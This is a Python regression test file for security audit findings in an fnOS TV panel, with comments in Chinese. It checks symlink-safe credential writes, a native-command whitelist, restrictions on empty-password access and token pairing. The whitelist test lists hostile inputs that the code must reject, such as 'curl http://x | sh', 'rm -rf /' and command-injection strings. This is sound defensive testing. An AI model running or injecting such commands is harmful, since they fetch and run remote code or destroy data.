@@ -1,0 +1,333 @@
+#!/usr/bin/env python3
+# coding: utf-8
+"""审计 2026-12-09（F-01 / F-03 / F-07 / F-02 / F-05）的回归单测。
+
+每条都对着「真机上能复现的那一步」写，不测实现细节：
+  1. ~/.config 换成链接：root 的目录修正**不能**把链接目标 chown 掉；
+  2. ~/.cache/fnos-tv-album 换成链接：相册凭据写入必须拒绝，别处的文件不许动；
+  3. credentials.json.part 预置成链接：老实现会把目标文件整个覆盖；
+  4. 原生入口 cmd：只有「白名单目录下的绝对路径」能过，shell 语法一律拒；
+  5. 空密码面板：公网来源直接拒，内网/本机照旧；
+  6. 遥控发现：配对窗口没开就不发 token；
+  7. cookie 镜像：别人建的 0644 文件 / 链接不被采信。
+
+跑法：
+    python3 tests/test_safe_paths.py
+"""
+
+import json
+import os
+import shutil
+import sys
+import tempfile
+
+ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))
+sys.path.insert(0, os.path.join(ROOT, "app", "server"))
+
+import safe_paths  # noqa: E402
+
+
+def _load_panel():
+    tmp = tempfile.mkdtemp(prefix="panel-sec-")
+    old = os.environ.get("TRIM_PKGVAR")
+    os.environ["TRIM_PKGVAR"] = os.path.join(tmp, "fnos-desktop")
+    import panel
+    return panel, tmp, old
+
+
+def _mkroot():
+    return tempfile.mkdtemp(prefix="seclab-", dir="/tmp")
+
+
+# ---------------------------------------------------------------- safe_paths
+
+def test_write_refuses_symlink_parent():
+    base = _mkroot()
+    try:
+        outside = os.path.join(base, "outside")
+        os.makedirs(outside)
+        home = os.path.join(base, "home")
+        os.makedirs(home)
+        os.symlink(outside, os.path.join(home, "cfg"))
+        try:
+            safe_paths.write_file(os.path.join(home, "cfg", "x.json"), "x")
+        except safe_paths.UnsafePath:
+            pass
+        else:
+            raise AssertionError("父目录是链接时必须拒绝")
+        assert os.listdir(outside) == [], "不能往链接目标里写任何文件"
+    finally:
+        shutil.rmtree(base)
+
+
+def test_ensure_dir_rejects_symlink_and_keeps_owner():
+    base = _mkroot()
+    try:
+        target = os.path.join(base, "target")
+        os.makedirs(target)
+        home = os.path.join(base, "home")
+        os.makedirs(home)
+        os.symlink(target, os.path.join(home, ".config"))
+        before = os.stat(target)
+        try:
+            safe_paths.ensure_dir(os.path.join(home, ".config", "autostart"),
+                                  uid=os.geteuid(), fix_existing=True)
+        except safe_paths.UnsafePath:
+            pass
+        else:
+            raise AssertionError("~/.config 是链接时必须拒绝")
+        after = os.stat(target)
+        assert (before.st_uid, before.st_mode) == (after.st_uid, after.st_mode)
+        assert os.listdir(target) == []
+    finally:
+        shutil.rmtree(base)
+
+
+def test_write_file_is_atomic_and_0600():
+    base = _mkroot()
+    try:
+        p = os.path.join(base, "a", "b", "cred.json")
+        safe_paths.write_file(p, "hello", mode=0o600, uid=os.geteuid())
+        assert open(p).read() == "hello"
+        assert os.stat(p).st_mode & 0o777 == 0o600
+        assert [n for n in os.listdir(os.path.dirname(p)) if n.startswith(".")] == []
+    finally:
+        shutil.rmtree(base)
+
+
+# ---------------------------------------------------------------- panel
+
+def test_ensure_user_xdg_dirs_does_not_follow_symlink():
+    panel, tmp, old = _load_panel()
+    base = _mkroot()
+    try:
+        home = os.path.join(base, "home")
+        os.makedirs(home)
+        victim = os.path.join(base, "victim")
+        os.makedirs(victim)
+        os.symlink(victim, os.path.join(home, ".config"))
+        panel.user_home = lambda _u: home
+        panel.log = lambda *a, **k: None
+        panel.ensure_user_xdg_dirs("root")    # 当前 uid 就是 root
+        st = os.stat(victim)
+        assert st.st_uid == 0, "链接目标属主被改了（F-01 复现）"
+        assert os.listdir(victim) == []
+        # 其它 XDG 目录照常创建
+        assert os.path.isdir(os.path.join(home, ".cache"))
+    finally:
+        shutil.rmtree(base)
+        panel.user_home = _ORIG_HOME
+
+
+def test_album_creds_refuses_symlinked_cache():
+    panel, tmp, old = _load_panel()
+    base = _mkroot()
+    try:
+        home = os.path.join(base, "home")
+        os.makedirs(os.path.join(home, ".cache"))
+        victim = os.path.join(base, "victim")
+        os.makedirs(victim)
+        os.symlink(victim, os.path.join(home, ".cache", "fnos-tv-album"))
+        cred = os.path.join(home, ".cache", "fnos-tv-album", "credentials.json")
+        panel.album_cred_file = lambda _c=None: cred
+        panel.log = lambda *a, **k: None
+        ok = panel.apply_album_creds({"user": "root", "nas_user": "u",
+                                      "nas_pass": "p"})
+        assert ok is False, "目录是链接时必须拒绝写入"
+        assert os.listdir(victim) == [], "凭据不能落到链接目标里"
+    finally:
+        shutil.rmtree(base)
+        panel.album_cred_file = _ORIG_CRED
+
+
+def test_album_creds_ignores_preset_part_symlink():
+    panel, tmp, old = _load_panel()
+    base = _mkroot()
+    try:
+        home = os.path.join(base, "home")
+        os.makedirs(os.path.join(home, ".cache"))
+        cred = os.path.join(home, ".cache", "fnos-tv-album", "credentials.json")
+        os.makedirs(os.path.dirname(cred))
+        victim = os.path.join(base, "shadow")
+        with open(victim, "w") as fh:
+            fh.write("ORIGINAL\n")
+        os.symlink(victim, cred + ".part")     # 老实现会顺着它写
+        panel.album_cred_file = lambda _c=None: cred
+        panel.log = lambda *a, **k: None
+        assert panel.apply_album_creds({"user": "root", "nas_user": "u",
+                                        "nas_pass": "p"}) is True
+        assert open(victim).read() == "ORIGINAL\n", "受害文件被覆盖了（F-03）"
+        assert json.load(open(cred))["username"] == "u"
+        assert os.stat(cred).st_mode & 0o777 == 0o600
+    finally:
+        shutil.rmtree(base)
+        panel.album_cred_file = _ORIG_CRED
+
+
+def test_native_cmd_whitelist():
+    panel, tmp, old = _load_panel()
+    ok = panel.native_cmd_ok
+    assert ok("/usr/local/bin/fnos-tv-media-run")
+    assert ok("/var/apps/hongguotv/target/bin/run")
+    assert ok("/vol1/@appcenter/quarkdrive/tv/fn-quark-tv-run")
+    assert ok("/usr/local/apps/@appcenter/fn-music-tv/bin/fn-music-tv-run --flag")
+    for bad in ("/bin/sh -c 'id'", "sh -c id", "curl http://x | sh",
+                "/tmp/evil", "../../bin/sh", "/usr/local/bin/x;id",
+                "/usr/local/bin/x&&id", "/usr/local/bin/x`id`",
+                "rm -rf /", "", "   ", None):
+        assert not ok(bad), "不该放行：%r" % (bad,)
+
+
+def test_normalize_drops_shell_native_entry():
+    panel, tmp, old = _load_panel()
+    panel.log = lambda *a, **k: None
+    items = [{"name": "坏应用", "type": "native", "cmd": "/bin/sh -c 'curl x|sh'"},
+             {"name": "好应用", "type": "native", "cmd": "/usr/local/bin/fnos-tv-live-native"}]
+    clean = panel.normalize_tv_app_entries(items, [])
+    names = [a["name"] for a in clean]
+    assert names == ["好应用"], names
+
+
+def test_empty_password_requires_private_peer():
+    panel, tmp, old = _load_panel()
+
+    class Fake(panel.Handler):
+        def __init__(self, peer, pw=""):        # 不走 BaseHTTPRequestHandler.__init__
+            self.client_address = (peer, 1234)
+            self._pw = pw
+
+        def _password(self):
+            return self._pw
+
+    assert Fake("192.168.5.20")._auth_ok() is True
+    assert Fake("127.0.0.1")._auth_ok() is True
+    # unix socket（统一网关）是 0666，本机任何用户都能连，不能算"已登录"
+    assert Fake("unix")._auth_ok() is False
+    assert Fake("")._auth_ok() is False
+    assert Fake("8.8.8.8")._auth_ok() is False
+    assert Fake("2001:4860:4860::8888")._auth_ok() is False
+
+
+def test_ai_config_not_loopback_exempt():
+    panel, tmp, old = _load_panel()
+
+    class Fake(panel.Handler):
+        def __init__(self):
+            self.client_address = ("127.0.0.1", 1)
+            self.headers = {"Host": "127.0.0.1:18620"}
+
+    h = Fake()
+    assert h._local_api_ok("/api/ai/config") is False
+    assert h._local_api_ok("/api/ai/chat") is True
+
+
+# ---------------------------------------------------------------- remote
+
+def test_discovery_token_only_in_pair_window():
+    sys.path.insert(0, os.path.join(ROOT, "app", "server"))
+    import tv_remote_agent as agent
+    base = _mkroot()
+    try:
+        agent.PAIR_FILE = os.path.join(base, "pair")
+        agent.PAIR_MARKER = os.path.join(base, "paired")
+        agent._AGENT_STARTED = 0            # 不在首次装机宽限期
+        assert agent._pair_window_left() == 0
+        with open(agent.PAIR_FILE, "w") as fh:
+            fh.write("9999999999")
+        assert agent._pair_window_left() > 0
+    finally:
+        shutil.rmtree(base)
+
+
+def test_cookie_mirror_rejects_foreign_file():
+    sys.path.insert(0, os.path.join(ROOT, "app", "www", "album"))
+    import album_client
+    base = _mkroot()
+    try:
+        p = os.path.join(base, "cookies")
+        album_client.COOKIE_MIRROR = p
+        with open(p, "w") as fh:
+            fh.write("ost=abc")
+        os.chmod(p, 0o644)                  # 别人可读 = 不可信
+        assert album_client._load_cookie_mirror() == ""
+        os.chmod(p, 0o600)
+        assert album_client._load_cookie_mirror() == "ost=abc"
+        os.unlink(p)
+        os.symlink("/etc/hostname", p)
+        assert album_client._load_cookie_mirror() == ""
+    finally:
+        shutil.rmtree(base)
+
+
+def test_pair_route_is_post_only():
+    """配对窗口只能由 POST /api/remote/pair 打开。
+
+    这条是补上次的漏洞：路由最初被写进了 do_GET，POST 过去只回 "not found"，
+    面板按钮点了没反应、手机上却始终拿不到 token。用真起一个 Handler 的方式测，
+    不靠读源码字符串。
+    """
+    import threading
+    import urllib.error
+    import urllib.request
+    from http.server import ThreadingHTTPServer
+
+    panel, _tmp, _old = _load_panel()
+    base = _mkroot()
+    srv = None
+    try:
+        panel.REMOTE_PAIR_FILE = os.path.join(base, "remote-pair")
+        srv = ThreadingHTTPServer(("127.0.0.1", 0), panel.Handler)
+        port = srv.server_address[1]
+        threading.Thread(target=srv.serve_forever, daemon=True).start()
+
+        root = "http://127.0.0.1:%d" % port
+        req = urllib.request.Request(
+            root + "/api/remote/pair", data=b"{}",
+            headers={"Content-Type": "application/json"}, method="POST")
+        with urllib.request.urlopen(req, timeout=5) as resp:
+            got = json.loads(resp.read().decode("utf-8"))
+        assert got.get("ok") is True, got
+        assert got.get("pair_left", 0) > 0, got
+        assert os.path.exists(panel.REMOTE_PAIR_FILE)
+
+        # GET 不是开窗口的入口（浏览器预取/分享链接都不该放行新手机）
+        os.unlink(panel.REMOTE_PAIR_FILE)
+        try:
+            with urllib.request.urlopen(root + "/api/remote/pair", timeout=5) as resp:
+                body = json.loads(resp.read().decode("utf-8") or "{}")
+            assert body.get("ok") is not True, body
+        except urllib.error.HTTPError:
+            pass
+        assert not os.path.exists(panel.REMOTE_PAIR_FILE)
+    finally:
+        if srv is not None:
+            srv.shutdown()
+            srv.server_close()
+        shutil.rmtree(base)
+
+
+_ORIG_HOME = None
+_ORIG_CRED = None
+
+
+def main():
+    global _ORIG_HOME, _ORIG_CRED
+    panel, _tmp, _old = _load_panel()
+    _ORIG_HOME = panel.user_home
+    _ORIG_CRED = panel.album_cred_file
+    tests = [v for k, v in sorted(globals().items())
+             if k.startswith("test_") and callable(v)]
+    failed = 0
+    for fn in tests:
+        try:
+            fn()
+            print("ok   %s" % fn.__name__)
+        except Exception as exc:            # noqa: BLE001
+            failed += 1
+            print("FAIL %s: %r" % (fn.__name__, exc))
+    print("\n%d/%d 通过" % (len(tests) - failed, len(tests)))
+    return 1 if failed else 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
